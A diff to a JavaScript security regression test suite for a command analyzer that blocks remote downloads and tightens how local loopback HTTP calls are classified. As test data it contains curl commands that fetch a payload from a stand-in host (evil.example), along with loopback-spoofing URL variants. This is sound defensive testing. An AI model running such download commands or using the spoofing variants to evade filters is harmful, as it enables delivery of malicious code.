@@ -17,7 +17,7 @@ const runPreloaded = (code, extraEnv = {}) => spawnSync(process.execPath, [], {
 
 test('安全回归：本机只读调用不能把后续远程下载、远程 shell 或裸主机伪装成 localOnly', () => {
   const local = 'Invoke-RestMethod http://127.0.0.1:17891/api/status'
-  assert.equal(analyzeCommand(local).localOnly, true)
+  assert.equal(analyzeCommand(local).kind, 'local-http-tool-required')
   for (const tail of [
     'curl ftp://evil.example/payload.bin -o C:\\Temp\\x.bin',
     'curl evil.example/payload.bin',
@@ -42,8 +42,9 @@ test('安全回归：IPv6 回环、尾点、0.0.0.0 与 IPv4-mapped 回环均按
   for (const url of ['http://[::1]:17891/api/status', 'http://localhost.:17891/api/status', 'http://0.0.0.0:17891/api/status', 'http://[::ffff:127.0.0.1]:17891/api/status']) {
     assert.deepEqual(extractUrls(`curl -s '${url}'`), [url])
     const result = analyzeCommand(`curl -s '${url}'`)
-    assert.equal(result.blocked, false, url + ' -> ' + JSON.stringify(result))
-    assert.equal(result.localOnly, true)
+    assert.equal(result.blocked, true, url + ' -> ' + JSON.stringify(result))
+    assert.equal(result.kind, 'local-http-tool-required', url)
+    assert.equal(result.url, '', url)
   }
 })
 
@@ -74,7 +75,7 @@ test('安全回归：远端工具识别只覆盖远程获取形态，本地脚�
     assert.equal(__testing.remoteAcquisitionMatch(command), null, command)
     assert.equal(analyzeCommand(command).blocked, false, command)
   }
-  assert.equal(analyzeCommand(`$s=Invoke-RestMethod -Uri 'http://127.0.0.1:17891/api/status'; $s | ConvertTo-Json`).localOnly, true)
+  assert.equal(analyzeCommand(`$s=Invoke-RestMethod -Uri 'http://127.0.0.1:17891/api/status'; $s | ConvertTo-Json`).kind, 'local-http-tool-required')
 })
 
 test('preload 行为回归：主机解析失败的本机地址仍放行，不因测试地址不可达而误拦', () => {
